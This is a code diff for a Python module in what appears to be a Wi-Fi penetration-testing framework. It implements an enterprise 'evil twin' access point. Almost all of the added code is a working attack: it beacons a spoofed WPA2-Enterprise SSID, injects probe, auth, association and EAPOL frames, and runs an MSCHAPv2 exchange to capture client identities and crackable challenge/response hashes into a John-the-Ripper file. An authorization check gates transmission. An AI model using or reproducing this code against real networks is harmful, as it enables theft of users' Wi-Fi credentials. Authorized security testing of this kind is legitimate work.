@@ -4,29 +4,33 @@
 
 Enterprise Wi-Fi authenticates over EAP (commonly PEAP-MSCHAPv2) against a
 server, not a pre-shared key. This module impersonates such a network: it stands
-the target SSID with its own EAP server, and a client that does not validate the
-server certificate completes MSCHAPv2 against it and leaks a crackable
-challenge/response plus its identity — while a client that validates the
-certificate refuses and leaks nothing. So a capture *is* the finding that the
+the target SSID as a WPA2-Enterprise access point and runs the 802.1X exchange,
+so a client that does not validate the server completes MSCHAPv2 against it and
+leaks a crackable challenge/response plus its identity — while a client that
+validates refuses and leaks nothing. So a capture *is* the finding that the
 client's certificate validation is off.
 
-It **transmits** (it beacons the impersonated SSID), so `start` is scope-gated at
-the core like the rogue AP: the SSID must be authorized before any radio work.
-The credential engine — the EAP/MSCHAPv2 parsing and the crackable NetNTLMv1
-output — is `eap.py`, pure and RFC-2759-checked; this module wires it to the
-radio and splits a capture by trust (the crackable material to an on-disk
-evidence file; the identity, a hash and the finding to the engagement log and
-the API). The EAP server **engine** is now complete — `eap.EapServer` drives the full
-MSCHAPv2 exchange (built on the parser/builders in `eap.py`) and captures the
-credential — so what remains is the on-air 802.1X/EAP transport (EAPOL via an
-authenticator the image does not carry, hostapd; `wpa_supplicant`'s AP mode cannot
-be one); `start` reports that honestly for now.
+The image carries no 802.1X authenticator (hostapd), and `wpa_supplicant`'s AP
+mode cannot be one, so the AP is stood **in software on a monitor interface**:
+`apframes.py` builds the beacon, the probe/auth/association responses and the
+EAPOL data frames; `eap.EapServer` drives the MSCHAPv2 exchange; and this module
+is the loop between them — beacon, take a client through association, run EAP
+over EAPOL, and capture. It **transmits**, so `start` is scope-gated at the core
+like the rogue AP: the SSID must be authorized before any radio work. A capture
+is split by trust (the crackable material to an on-disk evidence file; the
+identity, a hash and the finding to the engagement log and the API).
 """
 import os
+import socket
+import threading
 import time
 
-from . import eap, radio
+from . import apframes, capture, dot11, eap, radio, sniff
 from .module import Module, ModuleError, audit_wifi, register
+
+_RADIOTAP = b"\x00\x00\x08\x00\x00\x00\x00\x00"        # inject with defaults
+_MON = "pomet0"                                        # the twin's monitor vif
+EVILTWIN_BSSID = "02:00:00:e7:11:1c"                   # a locally-administered AP
 
 
 @register
@@ -41,12 +45,17 @@ class EvilTwin(Module):
         self._ssid = None
         self._channel = 1
         self._eap = "peap-mschapv2"
-        self._server = None
+        self._bssid = EVILTWIN_BSSID
         self._iface = None
+        self._mon = None
         self._running = False
-        self._started = None
         self._error = None
         self._captures = []
+        self._stations = {}             # client MAC -> eap.EapServer
+        self._seq = 0
+        self._stop = threading.Event()
+        self._thread = None
+        self._lock = threading.Lock()
 
     # --- lifecycle -----------------------------------------------------
 
@@ -59,9 +68,9 @@ class EvilTwin(Module):
             self._channel = int(channel)
         if eap is not None:
             e = str(eap).lower()
-            if e not in ("peap-mschapv2", "ttls-mschapv2"):
-                raise ModuleError("eviltwin: eap must be peap-mschapv2 or "
-                                  "ttls-mschapv2")
+            if e not in ("peap-mschapv2", "ttls-mschapv2", "mschapv2"):
+                raise ModuleError("eviltwin: eap must be peap-mschapv2, "
+                                  "ttls-mschapv2 or mschapv2")
             self._eap = e
 
     def start(self):
@@ -70,62 +79,153 @@ class EvilTwin(Module):
         if not self._ssid:
             raise ModuleError("eviltwin: set an ssid first (configure ssid=...)")
         # the scope gate, at the core and before any radio work: the SSID this
-        # twin would impersonate must be authorized (it transmits). A refused
-        # SSID never reaches the air — exactly as for the rogue AP.
+        # twin impersonates must be authorized (it transmits).
         ok, why = self.core.authorize_transmit("ssid", self._ssid,
                                                 module=self.NAME)
         if not ok:
             self._error = why
             raise ModuleError(f"eviltwin: refused — {why}")
-        # Standing the 802.1X/EAP server needs an authenticator the image does
-        # not carry; the credential engine (eap.py) is ready and tested. Report
-        # that honestly rather than stand a half-working AP.
-        present = radio.enterprise_ap_available()
-        self._error = "no 802.1X/EAP transport"
-        raise ModuleError(
-            "eviltwin: the enterprise evil twin's EAP server engine is ready "
-            "(eap.EapServer drives the full MSCHAPv2 exchange and captures the "
-            "credential), but it needs an 802.1X/EAP transport on the air — "
-            + ("hostapd is present; wiring EAPOL to the server is pending"
-               if present else
-               "no authenticator (hostapd) is in this image, and "
-               "wpa_supplicant's AP mode cannot be one") + ".")
+        if not radio.available():
+            raise ModuleError("eviltwin: iw/ip not found (cannot drive the radio)")
+        iface = audit_wifi(self.core.state_dir)
+        if not iface:
+            raise ModuleError("eviltwin: no audit radio — give a Wi-Fi "
+                              "interface the audit role first")
+        try:
+            self._mon = radio.monitor_up(iface, mon=_MON)
+            radio.set_channel(self._mon, self._channel)
+        except OSError as e:
+            raise ModuleError(f"eviltwin: {e}")
+        with self._lock:
+            self._stations = {}
+        self._iface, self._error, self._seq = iface, None, 0
+        self._running = True
+        self._stop.clear()
+        self._thread = threading.Thread(target=self._run, daemon=True)
+        self._thread.start()
+        self.core.log_event(event="eviltwin.start", ssid=self._ssid,
+                            bssid=self._bssid, channel=self._channel)
 
     def stop(self):
-        if self._running:
-            self.core.log_event(event="eviltwin.stop", ssid=self._ssid)
+        if not self._running:
+            return
+        self._stop.set()
+        t = self._thread
+        if t is not None:
+            t.join(timeout=2)
+        self._thread = None
+        if self._mon is not None:
+            radio.monitor_down(self._mon)
+            self._mon = None
+        if self._iface:
+            radio.link_up(self._iface)
         self._running = False
-        self._server = None
-        self._iface = None
+        self.core.log_event(event="eviltwin.stop", ssid=self._ssid)
 
     def running(self):
-        return self._running
+        return self._thread is not None and self._thread.is_alive()
 
-    # --- the capture pipeline (fed by the EAP server once it is up) -----
+    # --- the software AP loop (monitor inject + capture) ----------------
+
+    def _inject(self, sock, frame):
+        self._seq = (self._seq + 1) & 0xfff
+        try:
+            sock.send(_RADIOTAP + frame)
+        except OSError:
+            pass
+
+    def _run(self):
+        try:
+            sock = sniff.open_monitor(self._mon)
+        except OSError as e:
+            self._error = str(e)
+            self._running = False
+            return
+        last_beacon = 0.0
+        while not self._stop.is_set():
+            now = time.monotonic()
+            if now - last_beacon >= 0.1:
+                self._inject(sock, apframes.beacon(self._bssid, self._ssid,
+                                                   self._channel, self._seq))
+                last_beacon = now
+            try:
+                pkt = sock.recv(4096)
+            except socket.timeout:
+                continue
+            except OSError:
+                break
+            f = dot11.parse(pkt)
+            if f.ok:
+                self._handle(sock, f)
+        try:
+            sock.close()
+        except OSError:
+            pass
+
+    def _handle(self, sock, f):
+        sta = f.transmitter or f.addr2
+        if not sta or sta == self._bssid:
+            return
+        # a client's EAPOL (802.1X) data frame to us: drive the EAP exchange
+        payload = capture.eapol_payload(f)
+        if payload is not None:
+            if len(payload) >= 2 and payload[1] == 1:       # EAPOL-Start
+                self._begin(sock, sta)
+                return
+            srv = self._stations.get(sta)
+            eapp = apframes.eap_of_eapol(payload) if srv else None
+            if srv and eapp:
+                reply, cap = srv.feed(eapp)
+                if cap is not None:
+                    self._record(cap)
+                if reply is not None:
+                    self._inject(sock, apframes.data_eapol(
+                        self._bssid, sta, apframes.eapol(reply), self._seq))
+            return
+        # management: probe (for our SSID or wildcard) -> respond; auth -> auth;
+        # association -> associate and open the EAP exchange
+        if f.name == "probe-req" and f.ssid in (None, "", self._ssid):
+            self._inject(sock, apframes.probe_resp(self._bssid, sta, self._ssid,
+                                                   self._channel, self._seq))
+        elif f.name == "auth" and f.addr1 == self._bssid:
+            self._inject(sock, apframes.auth_resp(self._bssid, sta, self._seq))
+        elif f.name in ("assoc-req", "reassoc-req") and f.addr1 == self._bssid:
+            self._inject(sock, apframes.assoc_resp(self._bssid, sta, 1, self._seq))
+            self._begin(sock, sta)
+
+    def _begin(self, sock, sta):
+        """open a fresh EAP server session for @sta and send Request/Identity"""
+        srv = eap.EapServer(os.urandom(16), self._ssid)
+        with self._lock:
+            self._stations[sta] = srv
+        first = srv.start()
+        self._inject(sock, apframes.data_eapol(self._bssid, sta,
+                                               apframes.eapol(first), self._seq))
+
+    # --- the capture pipeline ------------------------------------------
 
     def begin_capture(self, auth_challenge, essid=None):
-        """open an EAP **server** session with the server's own
-        AuthenticatorChallenge — what `start` will drive once the 802.1X/EAP
-        transport stands up."""
-        self._server = eap.EapServer(auth_challenge, essid or self._ssid)
+        """open an EAP server session with a fixed AuthenticatorChallenge (tests)"""
+        srv = eap.EapServer(auth_challenge, essid or self._ssid)
+        self._stations["_test"] = srv
+        return srv
 
-    def server_hello(self):
+    def server_hello(self, sta="_test"):
         """the first frame the server sends (EAP-Request/Identity), or None"""
-        return self._server.start() if self._server else None
+        srv = self._stations.get(sta)
+        return srv.start() if srv else None
 
-    def drive(self, eap_bytes):
-        """run one step of the server exchange on a received EAP frame: return
-        ``(next_frame_or_None, public_capture_or_None)``, recording a capture
-        (split by trust) if a credential falls out."""
-        if self._server is None:
+    def drive(self, eap_bytes, sta="_test"):
+        """one step of @sta's server exchange on a received EAP frame:
+        ``(next_frame_or_None, public_capture_or_None)``."""
+        srv = self._stations.get(sta)
+        if srv is None:
             return None, None
-        reply, cap = self._server.feed(eap_bytes)
+        reply, cap = srv.feed(eap_bytes)
         return reply, (self._record(cap) if cap else None)
 
-    def ingest(self, eap_bytes):
-        """feed one EAP frame and return the public capture record, if any — a thin
-        wrapper over `drive` for callers that only want the capture."""
-        return self.drive(eap_bytes)[1]
+    def ingest(self, eap_bytes, sta="_test"):
+        return self.drive(eap_bytes, sta)[1]
 
     def _record(self, rec):
         """the crackable line to the on-disk evidence file; the identity, a hash
@@ -134,13 +234,14 @@ class EvilTwin(Module):
         capdir = os.path.join(self.core.state_dir, "captures")
         try:
             os.makedirs(capdir, exist_ok=True)
-            with open(os.path.join(capdir, "eviltwin.jtr"), "a") as f:
-                f.write(rec["jtr"] + "\n")
+            with open(os.path.join(capdir, "eviltwin.jtr"), "a") as fh:
+                fh.write(rec["jtr"] + "\n")
         except OSError:
             pass
         pub = {"ts": ts, "username": rec["username"], "essid": rec["essid"],
                "hash": rec["hash"], "validated_cert": rec["validated_cert"]}
-        self._captures.append(pub)
+        with self._lock:
+            self._captures.append(pub)
         self.core.log_event(event="eviltwin.capture", username=rec["username"],
                             essid=rec["essid"], hash=rec["hash"],
                             validated_cert=rec["validated_cert"])
@@ -149,12 +250,17 @@ class EvilTwin(Module):
     # --- reporting -----------------------------------------------------
 
     def captures(self):
-        return list(self._captures)
+        with self._lock:
+            return list(self._captures)
 
     def status(self):
         capfile = os.path.join(self.core.state_dir, "captures", "eviltwin.jtr")
-        return {"ssid": self._ssid, "channel": self._channel, "eap": self._eap,
-                "iface": self._iface, "running": self._running,
-                "captures": len(self._captures),
-                "file": capfile if self._captures else None,
-                "error": self._error}
+        with self._lock:
+            n_cap, n_sta = len(self._captures), len(
+                [k for k in self._stations if k != "_test"])
+        return {"ssid": self._ssid, "bssid": self._bssid,
+                "channel": self._channel, "eap": self._eap, "iface": self._iface,
+                "running": self.running(), "clients": n_sta, "captures": n_cap,
+                "file": capfile if n_cap else None, "error": self._error}
+
+
